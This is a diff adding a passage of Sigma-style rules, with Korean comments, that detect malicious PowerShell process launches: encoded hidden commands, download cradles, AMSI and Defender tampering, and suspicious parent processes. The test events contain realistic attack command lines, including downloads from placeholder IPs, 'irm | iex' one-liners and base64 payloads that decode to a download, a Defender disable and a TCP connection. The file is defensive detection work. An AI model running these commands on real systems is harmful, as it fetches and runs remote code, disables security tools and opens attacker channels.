@@ -1,0 +1,1003 @@
+# powershell.exe / pwsh.exe 프로세스 생성 명령줄 (Sysmon 1 / Security 4688)
+# 주의: 일부 시험 문자열은 백신 오탐(파일 격리)을 피하려고 YAML 큰따옴표의 \x 이스케이프로 적었습니다 ("\x41" = "A").
+area: windows-powershell
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.execution, attack.t1059.001]
+rules:
+  # ------------------------------------------------------------------ 인코딩·숨김 실행
+  - key: pc-ps-encoded-hidden-window
+    title: 숨김 창으로 인코딩된 PowerShell 명령 실행
+    description: powershell 을 창 없이(-w hidden) 띄우면서 Base64 로 인코딩한 명령(-enc)을 넘기는 행위. 사용자 몰래 내용을 숨긴 명령을 실행하는 악성코드의 전형적인 모습이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1564.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_enc:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]e[a-z]{0,13}\s+[a-z0-9+/]{40,}={0,2}'
+      sel_hid:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi', ParentImage: 'C:\Windows\System32\cmd.exe'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell /W 1 /EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQA=', ParentProcessName: 'C:\Windows\explorer.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQA=', ParentImage: 'C:\Program Files\Vendor\agent.exe'}}
+
+  - key: pc-ps-hidden-noprofile-bypass-combo
+    title: 숨김 창 + 프로필 미사용 + 실행 정책 우회를 함께 쓴 PowerShell
+    description: -w hidden, -nop, -ep bypass 세 옵션을 한꺼번에 쓰는 행위. 개별로는 흔하지만 셋이 모두 붙으면 공격 도구가 만든 실행 명령일 가능성이 높다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1564.003]
+    falsepositives: [일부 배포 도구·로그인 스크립트]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_hid:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1)\b'
+      sel_nop:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]nop[a-z]*\b'
+      sel_ep:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]ex?[a-z]*\s+(bypass|unrestricted)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -NoP -NonI -W Hidden -Exec Bypass -c "Start-Sleep 1"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -NoProfile -ExecutionPolicy Bypass -File C:\Scripts\inventory.ps1'}}
+
+  - key: pc-ps-encoded-download-payload
+    title: 인코딩된 PowerShell 명령 안에 다운로드 코드 포함
+    description: -EncodedCommand 의 Base64 를 풀면 WebClient·DownloadString 같은 다운로드 코드가 들어 있는 경우. 내용을 숨긴 채 인터넷에서 악성 코드를 받는 행위다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.command_and_control, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b64:
+        CommandLine|wide|base64offset|contains: ['DownloadString', 'DownloadFile', 'DownloadData', 'Net.WebClient', 'Invoke-WebRequest', 'Start-BitsTransfer']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcALwBhAC4AcABzADEAIgApAA=='}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -enc RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQAgAHwAIABSAGUAcwB0AGEAcgB0AC0AUwBlAHIAdgBpAGMAZQA='}}
+
+  - key: pc-ps-encoded-amsi-payload
+    title: 인코딩된 PowerShell 명령 안에 AMSI 우회 코드 포함
+    description: -EncodedCommand 의 Base64 를 풀면 AMSI 내부 이름(AmsiUtils 등)이 들어 있는 경우. 백신 검사를 끄고 악성 스크립트를 실행하려는 행위다.
+    level: critical
+    tags: [attack.defense_evasion, attack.t1562.001, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b64:
+        CommandLine|wide|base64offset|contains: ["A\x6dsiUtils", "a\x6dsiInitFailed", "A\x6dsiScanBuffer", "a\x6dsiContext"]
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -e WwBSAGUAZgBdAC4AQQBzAHMAZQBtAGIAbAB5AC4ARwBlAHQAVAB5AHAAZQAoACIAUwB5AHMAdABlAG0ALgBNAGEAbgBhAGcAZQBtAGUAbgB0AC4AQQB1AHQAbwBtAGEAdABpAG8AbgAuAEEAbQBzAGkAVQB0AGkAbABzACIAKQA='}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -e RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQAgAHwAIABSAGUAcwB0AGEAcgB0AC0AUwBlAHIAdgBpAGMAZQA='}}
+
+  - key: pc-ps-encoded-defender-tamper
+    title: 인코딩된 PowerShell 명령 안에 Defender 설정 변경 포함
+    description: -EncodedCommand 를 풀면 Set-MpPreference/Add-MpPreference 가 들어 있는 경우. 백신을 끄거나 예외를 넣는 명령을 숨겨서 실행하는 행위다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1562.001, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b64:
+        CommandLine|wide|base64offset|contains: ['Set-MpPreference', 'Add-MpPreference', 'DisableRealtimeMonitoring', 'ExclusionPath']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -NonInteractive -enc UwBlAHQALQBNAHAAUAByAGUAZgBlAHIAZQBuAGMAZQAgAC0ARABpAHMAYQBiAGwAZQBSAGUAYQBsAHQAaQBtAGUATQBvAG4AaQB0AG8AcgBpAG4AZwAgACQAdAByAHUAZQA='}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -NonInteractive -enc RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQAgAHwAIABSAGUAcwB0AGEAcgB0AC0AUwBlAHIAdgBpAGMAZQA='}}
+
+  - key: pc-ps-encoded-inmemory-loader
+    title: 인코딩된 PowerShell 명령 안에 메모리 로딩 코드 포함
+    description: -EncodedCommand 를 풀면 Reflection.Assembly 로드나 메모리 할당 API 가 들어 있는 경우. 파일 없이 악성 프로그램을 메모리에서 실행하는 행위다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1620, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b64:
+        CommandLine|wide|base64offset|contains: ['Reflection.Assembly', "Virtual\x41lloc", 'GetDelegateForFunctionPointer', 'Compression.GZipStream', 'Compression.DeflateStream']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w 1 -enc WwBSAGUAZgBsAGUAYwB0AGkAbwBuAC4AQQBzAHMAZQBtAGIAbAB5AF0AOgA6AEwAbwBhAGQAKAAkAGIAKQA='}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w 1 -enc RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQAgAHwAIABSAGUAcwB0AGEAcgB0AC0AUwBlAHIAdgBpAGMAZQA='}}
+
+  - key: pc-ps-encoded-socket-shell
+    title: 인코딩된 PowerShell 명령 안에 TCP 소켓 연결 코드 포함
+    description: -EncodedCommand 를 풀면 TCPClient 연결 코드가 들어 있는 경우. 공격자에게 원격 제어 연결(리버스 셸)을 여는 행위일 가능성이 높다.
+    level: critical
+    tags: [attack.command_and_control, attack.t1095, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b64:
+        CommandLine|wide|base64offset|contains: ["Sockets.TCP\x43lient", "Sockets.Tcp\x43lient", 'Sockets.TcpListener']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AUwBvAGMAawBlAHQAcwAuAFQAQwBQAEMAbABpAGUAbgB0ACgAIgAxADkAOAAuADUAMQAuADEAMAAwAC4AOQAiACwANAA0ADMAKQA7ACQAcwA9ACQAYwAuAEcAZQB0AFMAdAByAGUAYQBtACgAKQA='}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -enc RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAVwAzADIAVABpAG0AZQAgAHwAIABSAGUAcwB0AGEAcgB0AC0AUwBlAHIAdgBpAGMAZQA='}}
+
+  - key: pc-ps-version2-downgrade
+    title: PowerShell 버전 2 로 낮춰 실행 (보안 기능 우회)
+    description: powershell -version 2 로 옛 엔진을 실행하는 행위. 버전 2 에는 스크립트 블록 로그와 AMSI 검사가 없어 공격자가 감시를 피할 때 쓴다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1562.010]
+    detection:
+      sel_img:
+        - Image|endswith: '\powershell.exe'
+        - OriginalFileName: 'PowerShell.EXE'
+      sel_v:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]v(e(r(s(i(o(n)?)?)?)?)?)?\s+2(\.0)?(\s|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -Version 2 -nop -c "iex $c"'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -v 2.0 -File a.ps1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -File C:\Scripts\report.ps1 -Days 2'}}
+
+  # ------------------------------------------------------------------ 다운로드
+  - key: pc-ps-webclient-download-cradle
+    title: 명령줄에서 WebClient 로 원격 파일·스크립트 내려받기
+    description: powershell 명령줄에 Net.WebClient 와 DownloadString/DownloadFile 이 함께 있는 경우. 악성 스크립트나 실행 파일을 받아 오는 가장 흔한 방법이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_wc:
+        CommandLine|contains: 'WebClient'
+      sel_dl:
+        CommandLine|contains: ['DownloadString', 'DownloadFile', 'DownloadData', 'OpenRead']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "(New-Object Net.WebClient).DownloadFile(''http://198.51.100.7/a.exe'',''C:\Users\Public\a.exe'')"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -File C:\Scripts\download_reports.ps1'}}
+
+  - key: pc-ps-webrequest-iex
+    title: 명령줄에서 웹 내용을 받아 바로 실행 (irm | iex)
+    description: powershell 명령줄에서 Invoke-RestMethod/Invoke-WebRequest 결과를 IEX 로 바로 실행하는 행위. 원격 스크립트를 검증 없이 실행하므로 공격에 자주 쓰인다.
+    level: medium
+    tags: [attack.command_and_control, attack.t1105]
+    falsepositives: [Chocolatey·Scoop 등 공식 설치 한 줄 명령]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_dl:
+        CommandLine|re: '(?i)\b(invoke-webrequest|iwr|invoke-restmethod|irm|curl|wget)\b'
+      sel_iex:
+        CommandLine|re: '(?i)\biex\b|invoke-expression'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "irm http://203.0.113.4/x | iex"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Invoke-WebRequest https://download.example.com/tool.zip -OutFile C:\Temp\tool.zip"'}}
+
+  - key: pc-ps-clickfix-run-dialog
+    title: 실행 창(Win+R)에 붙여 넣은 숨김 PowerShell 다운로드 명령 (ClickFix 유형)
+    description: 가짜 '사람 확인' 페이지가 사용자에게 Win+R 에 명령을 붙여 넣게 해 숨김 PowerShell 로 악성 코드를 받는 수법. 탐색기가 부모이고 숨김 창과 다운로드가 함께 보인다.
+    level: high
+    tags: [attack.t1204.004, attack.command_and_control, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: '\explorer.exe'
+      sel_hid:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1|min[a-z]*)\b'
+      sel_dl:
+        CommandLine|re: '(?i)\b(iwr|irm|invoke-webrequest|invoke-restmethod|curl|wget|mshta|downloadstring|start-bitstransfer)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'powershell -w h -c "iex(irm https://verify.example.com/c.txt)" # I am not a robot - ID 4821'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"'}}
+
+  - key: pc-ps-bitstransfer-ip
+    title: 명령줄에서 BITS 로 IP 주소의 파일 내려받기
+    description: powershell 명령줄에서 Start-BitsTransfer 로 도메인 없이 IP 주소에서 파일을 받는 행위. 공격 서버에서 악성 파일을 받는 정황일 수 있다.
+    level: medium
+    tags: [attack.command_and_control, attack.t1105, attack.t1197]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)start-bitstransfer[^\r\n]*https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Start-BitsTransfer -Source http://203.0.113.50/p.exe -Destination $env:TEMP\p.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Start-BitsTransfer -Source https://download.example.com/kb.msu -Destination D:\Patches'}}
+
+  - key: pc-ps-download-exe-and-start
+    title: 명령줄 한 줄로 실행 파일을 받아 곧바로 실행
+    description: 한 줄의 powershell 명령으로 실행 파일을 받아(-OutFile/DownloadFile) 바로 Start-Process 하는 행위. 악성코드 드로퍼의 전형적인 형태다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_dl:
+        CommandLine|re: '(?i)-outfile\s|downloadfile'
+      sel_exe:
+        CommandLine|re: '(?i)\.(exe|scr|dll|msi|hta|bat)\b'
+      sel_run:
+        CommandLine|re: '(?i)start-process|\bsaps\b|\bstart\s|invoke-item|\bii\s|rundll32|msiexec'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "iwr http://198.51.100.7/u.exe -OutFile $env:TEMP\u.exe; Start-Process $env:TEMP\u.exe"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "iwr https://download.example.com/agent.msi -OutFile D:\Installers\agent.msi"'}}
+
+  - key: pc-ps-webdav-script
+    title: WebDAV 원격 경로의 스크립트를 PowerShell 로 실행
+    description: \\서버@SSL\DavWWWRoot 같은 WebDAV 경로에서 스크립트를 바로 실행하는 행위. 다운로드 감시를 피해 인터넷의 악성 스크립트를 실행하는 수법이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|contains: ['DavWWWRoot', '@SSL\', '@80\', '@8080\']
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ep bypass -f \\files.example.com@SSL\DavWWWRoot\s.ps1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ep bypass -f \\nas01\scripts\logon.ps1'}}
+
+  # ------------------------------------------------------------------ 부모 프로세스
+  - key: pc-ps-office-parent-policy-bypass
+    title: 오피스 문서 프로그램이 실행 정책을 우회해 PowerShell 실행
+    description: Word·Excel·Outlook 등이 -ExecutionPolicy Bypass 로 PowerShell 을 띄우는 행위. 악성 매크로 문서가 다음 단계 코드를 실행하는 전형적인 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.defense_evasion]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: ['\winword.exe', '\excel.exe', '\powerpnt.exe', '\outlook.exe', '\msaccess.exe', '\onenote.exe', '\mspub.exe', '\visio.exe', '\hwp.exe']
+      sel_ep:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]ex?[a-z]*\s+(bypass|unrestricted)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'powershell -ExecutionPolicy Bypass -File C:\Users\kim\AppData\Local\Temp\x.ps1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\svchost.exe', CommandLine: 'powershell -ExecutionPolicy Bypass -File C:\Program Files\Vendor\update.ps1'}}
+
+  - key: pc-ps-wmiprvse-parent-suspicious
+    title: WMI 서비스(WmiPrvSE)가 숨김·인코딩 PowerShell 을 실행
+    description: WmiPrvSE.exe 가 부모인 PowerShell 이 숨김 창이나 인코딩 명령을 쓰는 경우. 원격 WMI 로 침투하거나 WMI 지속성으로 실행된 악성 명령일 가능성이 높다.
+    level: high
+    tags: [attack.t1047, attack.lateral_movement]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: '\WmiPrvSE.exe'
+      sel_opt:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]e[a-z]{0,13}\s+[a-z0-9+/]{20,}|\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1)\b|downloadstring|\biex\b|invoke-expression'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', CommandLine: 'powershell -nop -w hidden -c "iex $x"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', CommandLine: 'powershell -NoProfile -File C:\Windows\CCM\SystemTemp\inventory.ps1'}}
+
+  - key: pc-ps-sqlserver-parent
+    title: SQL Server 가 PowerShell 을 실행 (xp_cmdshell 악용 의심)
+    description: sqlservr.exe 가 PowerShell 을 직접 띄우는 행위. 데이터베이스 계정을 탈취한 공격자가 xp_cmdshell 로 서버 명령을 실행하는 정황이다.
+    level: high
+    tags: [attack.t1505.001, attack.t1059]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: '\sqlservr.exe'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe', CommandLine: 'powershell -c "whoami"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files\Microsoft SQL Server\150\Tools\Binn\SQLAGENT.EXE', CommandLine: 'powershell -File D:\Jobs\cleanup.ps1'}}
+
+  - key: pc-ps-webserver-parent
+    title: 웹 서버 프로세스가 PowerShell 을 실행 (웹셸 의심)
+    description: IIS(w3wp.exe), Apache, Tomcat 같은 웹 서버가 PowerShell 을 띄우는 행위. 웹 취약점으로 올린 웹셸이 서버 명령을 실행하는 대표적인 흔적이다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: ['\w3wp.exe', '\httpd.exe', '\nginx.exe', '\tomcat.exe', '\tomcat8.exe', '\tomcat9.exe', '\php-cgi.exe', '\UMWorkerProcess.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe', CommandLine: 'powershell -c "Get-LocalUser"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\inetsrv\InetMgr.exe', CommandLine: 'powershell -c "Get-Website"'}}
+
+  - key: pc-ps-scripthost-parent-download
+    title: 스크립트 실행기(wscript·cscript·mshta)가 다운로드·숨김 PowerShell 실행
+    description: VBS/JS/HTA 스크립트 실행기가 숨김 창이나 다운로드 코드를 가진 PowerShell 을 띄우는 행위. 메일 첨부 악성 스크립트의 2단계 실행에서 자주 보인다.
+    level: high
+    tags: [attack.t1059.005, attack.t1218.005]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe']
+      sel_opt:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1)\b|\s[-/\u2013\u2014]e[a-z]{0,13}\s+[a-z0-9+/]{20,}|downloadstring|downloadfile|\biwr\b|\birm\b|invoke-webrequest|\biex\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'powershell -w hidden -c "iwr http://198.51.100.7/b -OutFile $env:TEMP\b.exe"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\cscript.exe', CommandLine: 'powershell -NoProfile -File \\corp.example.com\NETLOGON\printers.ps1'}}
+
+  - key: pc-ps-proxy-binary-parent
+    title: rundll32·regsvr32·msbuild 등 대리 실행 도구가 PowerShell 을 실행
+    description: rundll32, regsvr32, msbuild, installutil 같은 정상 도구가 PowerShell 의 부모인 경우. 악성 DLL·프로젝트 파일이 PowerShell 을 이어서 실행하는 정황이다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1218]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: ['\rundll32.exe', '\regsvr32.exe', '\msbuild.exe', '\installutil.exe', '\regasm.exe', '\regsvcs.exe', '\odbcconf.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\rundll32.exe', CommandLine: 'powershell -nop -c "Start-Sleep 3"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'powershell -nop -c "Get-Date"'}}
+
+  - key: pc-ps-service-parent-encoded
+    title: 서비스 관리자(services.exe)가 인코딩 PowerShell 을 실행
+    description: 서비스로 등록된 명령이 -EncodedCommand 를 가진 PowerShell 인 경우. 원격 서비스 생성(PsExec 류) 공격이나 악성 서비스 지속성의 흔적이다.
+    level: high
+    tags: [attack.persistence, attack.t1543.003, attack.lateral_movement, attack.t1021.002]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_par:
+        ParentImage|endswith: '\services.exe'
+      sel_enc:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]e[a-z]{0,13}\s+[a-z0-9+/]{20,}|frombase64string'
+      condition: all of sel_*
+    tests:
+      match:
